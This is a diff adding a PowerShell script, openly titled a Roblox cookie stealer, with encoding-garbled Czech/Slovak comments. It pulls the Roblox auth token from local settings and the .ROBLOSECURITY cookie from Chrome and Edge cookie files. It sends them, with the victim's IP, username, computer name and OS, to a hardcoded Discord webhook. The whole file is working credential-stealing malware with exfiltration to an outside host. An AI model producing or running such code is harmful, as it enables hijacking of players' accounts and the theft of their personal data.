@@ -1,0 +1,54 @@
+# Roblox cookie stealer ’ Discord webhook 2026
+# Nahra jen webhook URL (u~ tam je tvoj)
+
+$webhook = "https://discord.com/api/webhooks/1467896250274812036/w7Or-fPilBf6BDd5AsWciOLcIjW2-mby-i-lf9gUS0X0ATXAVLY2uXIp2WClXk_3Wp1R"
+
+function Send-ToDiscord($content) {
+    $payload = @{
+        content = $content
+        username = "Roblox Cookie Grabber"
+        avatar_url = "https://i.imgur.com/ROBLOX.png"  # fake icon
+    } | ConvertTo-Json -Compress
+
+    Invoke-RestMethod -Uri $webhook -Method Post -Body $payload -ContentType 'application/json'
+}
+
+# 1. Roblox client token
+$rbxPath = "$env:LOCALAPPDATA\Roblox\GlobalBasicSettings_13.xml"
+$rbxToken = $null
+if (Test-Path $rbxPath) {
+    $xml = Get-Content $rbxPath -Raw
+    if ($xml -match 'RBXAuthToken\s*=\s*"([^"]+)"') {
+        $rbxToken = $matches[1]
+        Send-ToDiscord "**ROBLOX Native Token nalezen:**`n$rbxToken`n`nIP: $((Invoke-RestMethod -Uri "http://ipinfo.io/json").ip)"
+    }
+}
+
+# 2. .ROBLOSECURITY z prohlí~e
+o (Chrome + Edge)
+$paths = @(
+    "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Cookies",
+    "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Cookies"
+)
+
+foreach ($p in $paths) {
+    if (Test-Path $p) {
+        $c = Get-Content $p -Raw -ErrorAction SilentlyContinue
+        if ($c -match '(_\|WARNING:DO-NOT-SHARE-THIS\..*?\|_)') {
+            $cookie = $matches[1]
+            Send-ToDiscord "**ROBLOSECURITY nalezen v prohlí~e
+i:**`n$cookie`n`nCesta: $p`nIP: $((Invoke-RestMethod -Uri "http://ipinfo.io/json").ip)"
+        }
+    }
+}
+
+# 3. Základní info o obti (pro lepaí pYehled)
+$info = @"
+**Obe info:**
+User: $env:USERNAME
+PC: $env:COMPUTERNAME
+OS: $([System.Environment]::OSVersion)
+Time: $(Get-Date)
+"@
+
+Send-ToDiscord $info
